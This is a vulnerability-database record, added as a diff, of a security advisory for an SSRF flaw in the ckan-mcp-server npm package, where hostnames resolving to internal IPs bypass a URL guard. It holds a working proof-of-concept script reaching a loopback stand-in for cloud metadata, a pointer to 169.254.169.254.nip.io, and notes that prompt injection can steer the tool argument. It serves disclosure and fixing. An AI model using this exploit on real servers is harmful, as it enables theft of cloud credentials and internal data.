@@ -1,0 +1,235 @@
+advisory_id: GHSA-798p-78g2-v556
+datasource_id: github_osv/GHSA-798p-78g2-v556
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-798p-78g2-v556/GHSA-798p-78g2-v556.json
+aliases:
+  - CVE-2026-61612
+summary: |
+  @aborruso/ckan-mcp-server has SSRF via DNS-name → internal IP — incomplete fix of CVE-2026-53509
+  ## Summary
+  The SSRF guard `validateServerUrl` (added for CVE-2026-33060, extended for CVE-2026-53509) validates only the **hostname string** and never resolves DNS. Any caller-supplied `server_url` whose hostname *resolves* to an internal address passes the guard, so the server issues requests to **loopback and cloud metadata (`169.254.169.254`)**. This is a third bypass of the same guard, still present in the current latest **0.4.107**, and it reaches IMDS — strictly more than CVE-2026-53509, which only reached loopback.
+
+  ## Affected / patched
+  - `@aborruso/ckan-mcp-server` (npm) — all versions with the guard, through **0.4.107** (current `latest`). The guard has never resolved DNS. No patch yet.
+
+  ## Severity
+  It is effectively **High** for the self-hosted **unauthenticated HTTP transport** (`TRANSPORT=http`, `POST /mcp`), where any remote client reaches IMDS/internal hosts directly. The official Cloudflare Worker endpoint is CF-sandboxed (cannot reach loopback/RFC-1918/IMDS).
+
+  ## Root cause — `src/utils/http.ts`, `validateServerUrl`
+  The guard blocks IP **literals** and three loopback alias strings, but does no name resolution:
+  ```ts
+  const hostname = parsed.hostname.toLowerCase();
+  if (new Set(['localhost','ip6-localhost','ip6-loopback']).has(hostname)) throw;   // string denylist
+  if (hostname.match(/^(\d+)\.(\d+)\.(\d+)\.(\d+)$/)) { /* block private/special IPv4 LITERALS */ }
+  // no DNS resolution → a hostname that RESOLVES to 127.0.0.1 / 169.254.169.254 / 10.x is allowed
+  ```
+  Both prior fixes only added literal strings to the denylist (CVE-2026-33060 added the guard; CVE-2026-53509 added `ip6-localhost`/`ip6-loopback`). The DNS-resolution gap — the actual root cause — remains. `server_url` is a caller-controlled argument (`z.string().url()`) on every tool, reaching `makeCkanRequest` (all CKAN tools) and `querySparqlEndpoint` (`sparql_query`). The sink is **non-blind**: a non-CKAN response is returned to the caller verbatim via `CKAN API returned success=false: <body>`.
+
+  > Note: numeric-IP encodings (decimal `2130706433`, short `127.1`, hex `0x7f.0.0.1`) do **not** bypass — Node's WHATWG `new URL()` canonicalizes them to dotted-decimal before the regex. Only the DNS-name vector bypasses.
+
+  ## Proof of concept
+  Drives the published server over the MCP protocol via the public `ckan_package_search` tool. Local-only: the loopback server stands in for an internal/IMDS endpoint.
+  ```sh
+  npm install @aborruso/ckan-mcp-server@0.4.107 @modelcontextprotocol/sdk
+  node poc.mjs
+  ```
+  ```js
+  import http from 'node:http';
+  import { Client } from "@modelcontextprotocol/sdk/client/index.js";
+  import { StdioClientTransport } from "@modelcontextprotocol/sdk/client/stdio.js";
+
+  const SECRET = 'INTERNAL-ONLY-IAM-CREDENTIALS-AKIAEXAMPLE';
+  const internal = http.createServer((_req, res) => {
+    res.writeHead(200, { 'content-type': 'application/json' });
+    res.end(JSON.stringify({ Token: SECRET }));                 // stand-in for an IMDS / internal response
+  });
+  await new Promise(r => internal.listen(0, '127.0.0.1', r));
+  const port = internal.address().port;
+
+  const client = new Client({ name: "ssrf-poc", version: "1.0.0" });
+  await client.connect(new StdioClientTransport({
+    command: "node", args: ["node_modules/@aborruso/ckan-mcp-server/dist/index.js"]
+  }));
+
+  // nip.io is public wildcard DNS: <ip>.nip.io -> <ip>. The guard sees hostname "127.0.0.1.nip.io"
+  // (not a literal, not in its denylist) and allows it; the request resolves to 127.0.0.1.
+  // Use 169.254.169.254.nip.io to reach IMDS on a cloud host.
+  const evil = `http://127.0.0.1.nip.io:${port}/`;
+  const res = await client.callTool({ name: "ckan_package_search", arguments: { server_url: evil, q: "x" } });
+
+  const text = res.content?.[0]?.text || JSON.stringify(res);
+  console.log("SSRF:", text.includes(SECRET) ? "YES — internal server reached, body returned to caller" : "no");
+  console.log(text.slice(0, 220));
+  await client.close(); internal.close();
+  ```
+  Output:
+  ```
+  SSRF: YES — internal server reached, body returned to caller
+  CKAN API returned success=false: {"Token":"INTERNAL-ONLY-IAM-CREDENTIALS-AKIAEXAMPLE"}
+  ```
+  A real attacker uses any domain with an A/AAAA record pointing at an internal IP, or DNS rebinding; `nip.io` just makes the PoC self-contained.
+
+  ## Impact
+  Caller-controlled SSRF to loopback, RFC-1918 hosts, and `169.254.169.254` (cloud IMDS → IAM credentials), with the response body returned to the caller (non-blind). In the default stdio deployment this requires prompt injection to steer the tool argument; the self-hosted HTTP transport is unauthenticated, so any remote client can trigger it directly.
+
+  ## Suggested fix
+  Resolve the hostname and validate **every resolved IP** against the private/special ranges, then **pin the connection to the validated IP** (custom `lookup`/agent) so a re-resolve cannot rebind to an internal address — or require the existing `CKAN_ALLOWED_DOMAINS` allowlist (default-deny, especially for the HTTP transport). A hostname-string denylist cannot close this class.
+impacted_packages:
+  - purl: pkg:npm/%40aborruso/ckan-mcp-server
+    affected_versions: vers:npm/<=0.4.107
+    fixed_versions: vers:npm/0.4.108
+    affected_packages:
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.3.1
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.3.2
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.0
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.1
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.2
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.3
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.4
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.5
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.6
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.7
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.8
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.9
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.10
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.11
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.13
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.14
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.15
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.16
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.17
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.18
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.19
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.20
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.21
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.22
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.23
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.24
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.25
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.26
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.27
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.28
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.29
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.30
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.31
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.32
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.33
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.35
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.36
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.37
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.38
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.39
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.40
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.41
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.42
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.43
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.44
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.45
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.46
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.48
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.49
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.50
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.51
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.52
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.53
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.54
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.55
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.56
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.57
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.58
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.59
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.60
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.62
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.63
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.64
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.65
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.66
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.67
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.68
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.69
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.72
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.73
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.76
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.77
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.78
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.79
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.80
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.81
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.82
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.83
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.84
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.85
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.86
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.87
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.88
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.89
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.90
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.91
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.92
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.93
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.94
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.95
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.96
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.97
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.98
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.99
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.105
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.106
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.107
+    fixed_packages:
+      - pkg:npm/%40aborruso/ckan-mcp-server@0.4.108
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/ondata/ckan-mcp-server
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/ondata/ckan-mcp-server
+        commit: bb7439b553b9f965adc3d43bcd415c42eebe2f40
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:N/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-798p-78g2-v556/GHSA-798p-78g2-v556.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-918
+references:
+  - url: https://github.com/ondata/ckan-mcp-server
+    reference_type:
+    reference_id:
+  - url: https://github.com/ondata/ckan-mcp-server/commit/bb7439b553b9f965adc3d43bcd415c42eebe2f40
+    reference_type: other
+    reference_id: bb7439b553b9f965adc3d43bcd415c42eebe2f40
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-61612
+    reference_type:
+    reference_id: CVE-2026-61612
+  - url: https://github.com/advisories/GHSA-3xm7-qw7j-qc8v
+    reference_type:
+    reference_id: GHSA-3xm7-qw7j-qc8v
+  - url: https://github.com/ondata/ckan-mcp-server/security/advisories/GHSA-798p-78g2-v556
+    reference_type: other
+    reference_id: GHSA-798p-78g2-v556
+  - url: https://github.com/advisories/GHSA-g84h-j7jj-x32p
+    reference_type:
+    reference_id: GHSA-g84h-j7jj-x32p
+  - url: https://github.com/ondata/ckan-mcp-server/releases/tag/v0.4.108
+    reference_type: other
+    reference_id: v0.4.108
+exploits: []
+status: Published
+date_published: '2026-09-22 14:51:20+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.1'
+  risk_score: '2.5'
